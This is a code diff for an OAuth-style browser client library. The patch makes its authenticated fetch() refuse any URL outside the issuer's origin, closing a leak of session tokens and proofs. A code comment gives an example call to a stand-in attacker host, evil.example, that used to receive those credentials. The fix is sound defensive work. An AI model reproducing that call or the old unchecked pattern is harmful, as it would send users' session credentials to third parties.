@@ -183,6 +183,7 @@ export async function createBroauthClient(
   await ensureWasm(options.wasm);
 
   const issuer = options.issuer.replace(/\/+$/, "");
+  const issuerOrigin = new URL(issuer).origin;
   const storage = options.storage ?? memoryStorage();
   const doFetch = options.fetch ?? globalThis.fetch;
   if (typeof doFetch !== "function") {
@@ -271,7 +272,24 @@ export async function createBroauthClient(
     if (!sessionId) {
       throw new BroauthError("not authenticated - call login() first", 401);
     }
-    const url = path.startsWith("http") ? new URL(path) : new URL(issuer + path);
+    // The session token and its proof go to the issuer and nowhere else. This
+    // was documented ("an absolute URL on the issuer origin") but never
+    // enforced: `fetch("https://evil.example/")` sent both to that host
+    // (test/origin.test.mjs). A path keeps being appended to the issuer, so an
+    // issuer with a path prefix still works.
+    let url: URL;
+    try {
+      url = path.startsWith("/") ? new URL(issuer + path) : new URL(path);
+    } catch {
+      throw new BroauthError(`not a path or an absolute URL: ${path}`, 0, "invalid_url");
+    }
+    if (url.origin !== issuerOrigin) {
+      throw new BroauthError(
+        `refusing to send the session to ${url.origin}: fetch() only calls the issuer (${issuerOrigin})`,
+        0,
+        "foreign_origin",
+      );
+    }
     const method = (requestInit.method ?? "GET").toUpperCase();
     // RFC 9449 `htu`: the absolute request URL without query or fragment. The
     // server rejects a bare path, which would bind the proof to no host.
